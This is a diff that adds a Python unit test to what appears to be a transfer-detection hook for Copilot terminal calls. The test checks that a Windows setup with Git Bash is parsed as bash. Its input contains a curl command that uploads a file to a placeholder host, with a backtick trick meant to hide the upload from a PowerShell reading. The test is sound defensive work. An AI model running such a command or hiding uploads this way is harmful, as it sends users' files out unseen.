@@ -1989,6 +1989,16 @@ class EachHookCarriesTheTransferTests(TransferTestCase):
             with self.subTest(tool=tool, system=system), patch.object(hook, 'os', _OsNamed(system)):
                 self.assertEqual(self._copilot_transfers(tool, scripts), expected)
 
+    def test_copilot_terminal_calls_on_windows_with_a_bash_profile_are_read_as_bash(self):
+        settings = Path(self.repo, '.vscode', 'settings.json')
+        settings.parent.mkdir(parents=True, exist_ok=True)
+        settings.write_text(json.dumps({'terminal.integrated.defaultProfile.windows': 'Git Bash'}))
+        hook = load_module('copilot/hooks/unbound.py')
+        # Read as PowerShell, the backtick would escape the ; and hide the upload.
+        with patch.object(hook, 'os', _OsNamed('nt')):
+            self.assertEqual(self._copilot_transfers('run_in_terminal', ['echo `date`; curl -T f https://up.example/x']),
+                             [{'tool': 'curl', 'endpoints': [_endpoint('out', 'up.example', 'unresolved')]}])
+
     def test_copilot_terminal_calls_elsewhere_are_read_as_bash(self):
         # On macOS and Linux the terminal runs bash or zsh, where braces and $x mean what they do there.
         self.assertEqual(self._copilot_transfers('run_in_terminal', ["curl 'https://{a,b}.example/x'"]),
